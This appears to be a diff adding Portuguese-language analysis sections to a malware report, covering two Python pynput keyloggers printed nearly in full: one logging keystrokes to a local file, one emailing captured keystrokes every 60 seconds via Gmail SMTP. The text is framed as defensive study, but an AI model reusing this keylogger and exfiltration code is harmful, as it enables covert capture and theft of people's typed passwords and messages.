@@ -156,3 +156,120 @@ def main():
     print("Arquivos restaurados com sucesso")
 ````
 - Imprime "Arquivos restaurados com sucesso" ao término do laço, mesmo que test_files esteja vazio (sem validação de quantidade processada).
+
+
+
+## Relatório Técnico — Análise de Keylogger Local em Python (pynput)
+  Aviso Educacional e Ético: Este relatório tem finalidade estritamente educacional e defensiva (análise de ameaças, threat modeling, detecção de endpoints e resposta a incidentes). Execute códigos de captura de eventos apenas em máquinas virtuais isoladas, com consentimento explícito e para fins de estudo.
+
+## Análise Detalhada do Código
+## Conjunto de Exclusão (IGNORAR)
+````
+from pynput import keyboard
+
+IGNORAR = {
+    keyboard.Key.shift,
+    keyboard.Key.shift_r,
+    keyboard.Key.ctrl_l,
+    keyboard.Key.alt_l,
+    keyboard.Key.alt_r,
+    keyboard.Key.caps_lock,
+    keyboard.Key.cmd
+}
+````
+- Utiliza um set para consulta em tempo médio constante (O(1)).
+- Cobre variações comuns como shift, shift_r, ctrl_l, alt_l, alt_r, caps_lock e cmd, mas deixa de fora variantes simétricas como ctrl_r ou teclas de função/navegação.
+
+## Captura de Caracteres Imprimíveis e Teclas Especiais
+````
+def on_press(key):
+    try:
+        with open("log.txt", "a", encoding="utf-8") as f:
+            f.write(key.char)
+
+    except AttributeError:
+        with open("log.txt", "a", encoding="utf-8") as f:
+            if key == keyboard.Key.space:
+                f.write(" ")
+            elif key == keyboard.Key.enter:
+                f.write("\n")
+            elif key == keyboard.Key.tab:
+                f.write("\t")
+            elif key == keyboard.Key.backspace:
+                f.write(" ")
+            elif key == keyboard.Key.enteresc:
+                f.write(" [ESC] ")
+            elif key in IGNORAR:
+                pass
+            else:
+                f.write(f"[{key}]")
+````
+- Ponto positivo em relação aos scripts anteriores: usa gerenciador de contexto with open(..., "a", encoding="utf-8"), evitando vazamento de descritores e tratando acentuação/UTF-8.
+- Fluxo de exceção: teclas especiais do pynput não possuem .char, disparando AttributeError e caindo no mapeamento condicional.
+- Mapeamento de backspace: grava um espaço (" ") em vez de tratar correção ou marcador explícito, o que altera a legibilidade do texto reconstruído.
+
+## Inicialização do Listener
+````
+with keyboard.Listener(on_press=on_press) as listener:
+    listener.join()
+````
+
+
+##Relatório Técnico — Análise de Keylogger com Exfiltração via SMTP (pynput + smtplib)
+
+## Variáveis Globais e Credenciais
+````
+log = " "
+
+EMAIL_ORIGEM = "emailorigem@gmail.com"
+EMAIL_DESTINO = "emaildestino@gmail.com"
+SENHA_EMAIL = "suasenhaaqui"
+````
+
+## Rotina de Exfiltração (enviar_email)
+````
+def enviar_email():
+    global log
+    if log:
+        msg = MIMEText(log)
+        msg['Subject'] = "Dados capturados"
+        msg['From'] = EMAIL_ORIGEM
+        msg['To'] = EMAIL_DESTINO
+        try:
+            server = smtplib.SMTP("smtp.gmail.com", 587)
+            server.starttls()
+            server.login(EMAIL_ORIGEM, SENHA_EMAIL)
+            server.send_message(msg)
+            server.quit()
+        except Exception as e:
+            print("Erro ao enviar", e)
+
+        log = " "
+
+    # agendar o envio
+    Timer(60, enviar_email).start()
+    
+````
+- O bloco try/except captura falhas de rede/autenticação (como Connection unexpectedly closed), mas não impede a execução de log = " " logo em seguida — descartando o buffer mesmo quando o envio falha.
+- Timer(60, enviar_email).start() cria uma nova thread a cada 60 segundos sem referência para cancelamento (cancel()).
+
+## Callback de Teclado (on_press)
+````
+def on_press(key):
+    global log
+    try:
+        log+= key.char
+    except AttributeError:
+        if key == keyboard.Key.space:
+            log+= " "
+        elif key == keyboard.Key.enter:
+            log+= "\n"
+        elif key == keyboard.Key.backspace:
+            log+= "[<]"
+        else:
+            pass #ignorar control shift, etc
+````
+- Mantém o buffer exclusivamente em memória (reduzindo I/O de disco em relação ao logger que abre log.txt a cada tecla, mas aumentando o risco de perda de dados se o processo cair).
+- Acessa log de forma concorrente com enviar_email() sem threading.Lock.
+
+
